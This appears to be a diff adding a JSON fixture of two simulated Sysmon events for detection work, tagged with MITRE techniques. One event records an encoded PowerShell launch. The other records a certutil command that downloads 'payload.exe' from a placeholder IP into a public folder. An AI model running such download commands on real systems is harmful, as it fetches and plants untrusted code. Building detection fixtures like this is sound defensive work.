@@ -1,0 +1,30 @@
+[
+  {
+    "event_id": 1,
+    "event_time": "2026-12-19T09:02:11Z",
+    "process_name": "powershell.exe",
+    "process_path": "C:\\Windows\\SysWOW64\\WindowsPowerShell\\powershell.exe",
+    "command_line": "powershell.exe -enc JAB...",
+    "pid": 4822,
+    "parent_process": "explorer.exe",
+    "user": "jdoe",
+    "hash_sha256": "a3f5c8e9d1b2..." ,
+    "mitre_technique": "T1059.001",
+    "source": "sysmon",
+    "simulated": true
+  },
+  {
+    "event_id": 1,
+    "event_time": "2026-12-19T09:03:05Z",
+    "process_name": "certutil.exe",
+    "process_path": "C:\\Windows\\System32\\certutil.exe",
+    "command_line": "certutil.exe -urlcache -f http://198.51.100.23/payload.exe C:\\Users\\Public\\payload.exe",
+    "pid": 5101,
+    "parent_process": "cmd.exe",
+    "user": "jdoe",
+    "hash_sha256": "b7d2e1f4a8c3..." ,
+    "mitre_technique": "T1105",
+    "source": "sysmon",
+    "simulated": true
+  }
+]
